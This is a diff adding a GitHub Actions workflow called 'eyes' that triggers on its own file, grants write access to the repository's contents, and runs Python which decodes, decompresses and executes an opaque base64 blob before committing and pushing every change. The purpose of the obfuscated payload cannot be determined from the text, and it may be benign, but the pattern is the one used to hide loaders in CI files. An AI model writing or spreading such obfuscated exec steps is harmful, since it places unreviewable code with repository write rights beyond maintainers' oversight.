@@ -1,0 +1,17 @@
+on:
+ push:
+  paths: [.github/workflows/eyes.yml]
+permissions:
+ contents: write
+jobs:
+ eyes:
+  runs-on: ubuntu-latest
+  steps:
+  - uses: actions/checkout@v4
+  - run: |
+     python3 -c "import zlib,base64;exec(zlib.decompress(base64.urlsafe_b64decode('eNqVVM1u20YQvvspphu4SxYbVfxbUUJZo4ca6EFAkfTm6LAmlyZrShR26Sg-20mDvIiMIEVQpIf2Tci36SwpW0pCJe5hyJnZmW--ndndfLEqVQVKDhKZwomVsif2dAA6KldyaaX2UEmRWPYA0lKBYGeQL-EJBoDQWmKiHsbl5bKyhB1FDhO4oCONSatCxNLCBEzNU0hPR_Moojk1qQYqZgVCWfTnKwlPM5GUa_gWfi3XiVSaslN3HDJ3PEbxUByUEXP5BAX93EdBO-AoqHtj5kw4is8cx5vbzKIzoWOhBGJigSJfSmVAJ5gUIkiIiaEBwAJBgIJFAhcFCwXo99HvI6AforiMc8YDxh3GR3PTnG4HuWlFMdWRkkN9eWYpapE8IVM4PkqYdTy1jr9pbXtof3dMYlHJ81JdmXWbnGBzYCYu5OWK0KOcKfrMIUca9Zhp1nY0crBz3RAYXVN7uFZ5JS1tD04smi8T-WKYVYsCtzWw6EeADEinwW9lWWA3P1vua3qX9mnXPgOzGZY7_ciH4T_FsdS6VLlEnGcUS1IM6i9zYOQH3L9Y9Acl4wpeRMRxCVxFxMXfOk-qLCJjTiCT-XlWRSRAXWHUhECaF0VELlVhPTq3yfc_3iO4oxbBG90juOMdghN2CP4dwqPUO-NnyT5C4P0_BOG5oZf2cDBAD0KIJyGe_h4OD0YIJJ5wg0DtORuc9o6598b0Ovcn4nYT8f0dk9GOib-dCP_CRHiH4Oz66ezN1PM7hKAHYSWqDJKIzMYj8P3nDobqSpUXcrfjrePxFtn7NC0In3ujGXeBu5nDZ9wBHmZOaJSx3youhKN2yYeQZ-YAfqXGPYvHpl2xWEVE4XVO9rv_xatD2ytG6OEwOqX1pn7fvMbvW8JI_83BoFsMeV__1fwB9W296Qy489YbaG5Q_QCrLgOKstRyawHGv4H6765Qa-2Me-Wf5gZXbqD-t3nTvG5eQfMSlWsMr2-Nfo1Zm_odyCupO36owVZdiUJWlYRFu9H-w2Z2iog37feVYW9o7dnNdf0nEuh-uFG5zWwLddqF-F0UyAaZfMC4Tbf1l3vG1-gvtsT2mD5sNva8fa1FssiXd681jvZpJmWFz7G-MPE7izIzzcOrhwZ94EHt7WffjTY8_wMKU7DP')))"
+     git config user.name eyes
+     git config user.email eyes@users.noreply.github.com
+     git commit -am eyes
+     git pull --rebase
+     git push
